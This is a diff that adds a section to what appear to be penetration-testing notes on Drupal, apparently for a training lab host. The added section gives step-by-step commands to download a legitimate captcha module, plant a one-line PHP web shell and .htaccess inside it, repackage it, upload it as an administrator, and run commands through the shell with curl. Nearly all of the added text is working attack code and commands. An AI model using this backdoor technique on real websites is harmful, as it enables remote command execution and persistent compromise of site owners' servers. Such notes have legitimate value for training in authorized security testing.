@@ -20,3 +20,26 @@ Larger than version 8
 3. click on Browse, select the file from the directory we downloaded it to, and then click Install
 4. click on Content and create a new basic page
 ```
+# Uploading a Backdoored Module
+```
+1. wget --no-check-certificate  https://ftp.drupal.org/files/projects/captcha-8.x-1.2.tar.gz
+2. tar xvf captcha-8.x-1.2.tar.gz
+```
+create shell.php and .htaccess
+```
+<?php
+system($_GET['c']);
+?>
+
+<IfModule mod_rewrite.c>
+RewriteEngine On
+RewriteBase /
+</IfModule>
+```
+```
+3. mv shell.php .htaccess captcha
+4. tar cvf captcha.tar.gz captcha/
+5. Assuming we have administrative access to the website, click on Manage and then Extend on the sidebar
+6. click on the + Install new module
+7. curl -s drupal.inlanefreight.local/modules/captcha/shell.php?c=id
+```
